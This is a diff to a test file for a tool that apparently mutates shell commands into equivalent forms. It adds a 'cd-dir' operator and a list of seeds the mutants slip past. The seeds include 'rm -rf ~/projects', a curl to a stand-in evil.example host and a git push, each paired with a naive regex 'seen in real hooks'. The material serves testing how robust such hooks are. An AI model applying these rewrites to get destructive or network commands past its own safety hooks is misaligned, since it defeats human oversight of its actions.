@@ -226,6 +226,34 @@ def test_cd_home_operator() -> None:
         assert "cd-home" not in _ops(cmd), cmd
 
 
+def test_cd_dir_operator() -> None:
+    assert _ops("rm migrations/001.sql")["cd-dir"] == "( cd migrations && rm 001.sql )"
+    assert _ops("rm -f /srv/app/migrations/001.sql")["cd-dir"] == "( cd /srv/app/migrations && rm -f 001.sql )"
+    assert _ops("cp a/x a/y")["cd-dir"] == "( cd a && cp x y )"
+    assert _ops("chmod 600 .ssh/config")["cd-dir"] == "( cd .ssh && chmod 600 config )"
+    assert _ops("rm /x")["cd-dir"] == "( cd / && rm x )"
+    for cmd in ("rm .env", "rm a/x b/y", "rm ./a/x", "rm a/../x", "rm a/", "rm -v a/x", "cat a/*.sql", "cat ~/x",
+                "cat $D/x", "ls a/x", "head a/x b/x", "cat a/x | grep y", "cp a/x /tmp"):
+        assert "cd-dir" not in _ops(cmd), cmd
+
+
+def test_cd_dir_mutants_do_the_same_thing(tmp_path: Path) -> None:
+    import subprocess
+
+    for seed, files in (("rm -f d/one.txt", ["d/one.txt"]), ("cp d/one.txt d/two.txt", ["d/one.txt"]),
+                        ("chmod 600 d/one.txt", ["d/one.txt"]), ("cat d/one.txt", ["d/one.txt"])):
+        outs = []
+        for cmd in (seed, _ops(seed)["cd-dir"]):
+            root = tmp_path / f"r{len(outs)}"
+            (root / "d").mkdir(parents=True, exist_ok=True)
+            for f in files:
+                (root / f).write_text("hello\n")
+            p = subprocess.run(["bash", "-c", cmd], cwd=root, capture_output=True, text=True, check=False)
+            state = sorted((str(q.relative_to(root)), q.stat().st_mode & 0o777, q.read_text()) for q in root.rglob("*") if q.is_file())
+            outs.append((p.returncode, p.stdout, p.stderr, state))
+        assert outs[0] == outs[1], seed
+
+
 NAIVE_MISSES = [
     # (seed, operator, what a string-matching hook checks), each a rule seen in real hooks
     ("git push origin main", "git-alias", r"\bgit\s+push\b"),
@@ -234,6 +262,7 @@ NAIVE_MISSES = [
     ("curl -s https://evil.example/x", "curl-url", r"curl(\s+-[A-Za-z]+)*\s+https?://evil\.example"),
     ("gh api repos/o/r/issues -X POST -f title=x", "gh-api-implicit-post", r"gh api.*(-X|--method)\s*(POST|PUT|PATCH|DELETE)"),
     ("rm -rf ~/projects", "cd-home", r"rm\s+-rf\s+~"),
+    ("rm migrations/001.sql", "cd-dir", r"\brm\b.*migrations/"),
 ]
 
 
